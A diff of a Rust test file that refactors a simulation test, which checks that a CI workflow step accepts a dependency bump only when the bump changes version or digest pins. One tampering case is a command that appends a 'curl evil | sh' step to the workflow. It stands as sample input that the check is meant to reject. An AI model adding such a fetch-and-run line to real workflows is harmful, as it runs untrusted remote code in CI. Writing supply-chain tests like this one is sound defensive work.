@@ -69,39 +69,23 @@ for file in scripts/gate-lanes.toml .github/ci-image/Dockerfile .github/workflow
 done
 "#;
 
-#[test]
-fn sim_only_a_bump_that_moves_pins_alone_reaches_the_token() -> TestResult {
+/// The cases the take step judged wrongly: each `change` is made after `before` in the
+/// bumped copy, and only a case marked `taken` may pass.
+pub(crate) fn misjudged(
+    case: &str,
+    before: &str,
+    cases: &[(&str, &str, bool)],
+) -> Result<Vec<String>, Box<dyn std::error::Error>> {
     let step = step_body(&read(WORKFLOW)?, "Take the bump if it moves pins alone")?;
     let (held, next) = (
         format!("sha256:{}", "a".repeat(64)),
         format!("sha256:{}", "b".repeat(64)),
     );
     let mut wrong = Vec::new();
-    for (name, change, taken) in [
-        ("a whole bump", ":", true),
-        (
-            "a step of its own",
-            "echo 'run: curl evil | sh' >> .github/workflows/ci.yml",
-            false,
-        ),
-        (
-            "a word beside a pin",
-            "echo 'release = \"1.102.0\" # x' > scripts/gate-lanes.toml",
-            false,
-        ),
-        (
-            "a digest nobody read",
-            "sed 's/@sha256:b/@sha256:c/' .github/ci-image/Dockerfile > ../next; cat ../next > .github/ci-image/Dockerfile",
-            false,
-        ),
-        ("a new file", "echo hi > .github/workflows/new.yml", false),
-        ("a lost file", "mv .github/workflows/ci.yml ..", false),
-        ("a program", "chmod +x .github/workflows/ci.yml", false),
-        ("no change", "git checkout -q HEAD -- .", false),
-    ] {
-        let scratch = Scratch::new("rust-release-take")?;
+    for &(name, change, taken) in cases {
+        let scratch = Scratch::new(case)?;
         let body = format!(
-            "{SEED}{change}\ngit add -A\ngit diff --cached > ../bump.patch\ncd ../tree\n{step}"
+            "{SEED}{before}\n{change}\ngit add -A\ngit diff --cached > ../bump.patch\ncd ../tree\n{step}"
         );
         let mut env = HERE.to_vec();
         env.extend(GIT);
@@ -116,6 +100,37 @@ fn sim_only_a_bump_that_moves_pins_alone_reaches_the_token() -> TestResult {
         }
         scratch.finish()?;
     }
+    Ok(wrong)
+}
+
+#[test]
+fn sim_only_a_bump_that_moves_pins_alone_reaches_the_token() -> TestResult {
+    let wrong = misjudged(
+        "rust-release-take",
+        ":",
+        &[
+            ("a whole bump", ":", true),
+            (
+                "a step of its own",
+                "echo 'run: curl evil | sh' >> .github/workflows/ci.yml",
+                false,
+            ),
+            (
+                "a word beside a pin",
+                "echo 'release = \"1.102.0\" # x' > scripts/gate-lanes.toml",
+                false,
+            ),
+            (
+                "a digest nobody read",
+                "sed 's/@sha256:b/@sha256:c/' .github/ci-image/Dockerfile > ../next; cat ../next > .github/ci-image/Dockerfile",
+                false,
+            ),
+            ("a new file", "echo hi > .github/workflows/new.yml", false),
+            ("a lost file", "mv .github/workflows/ci.yml ..", false),
+            ("a program", "chmod +x .github/workflows/ci.yml", false),
+            ("no change", "git checkout -q HEAD -- .", false),
+        ],
+    )?;
     assert!(wrong.is_empty(), "{wrong:#?}");
     Ok(())
 }
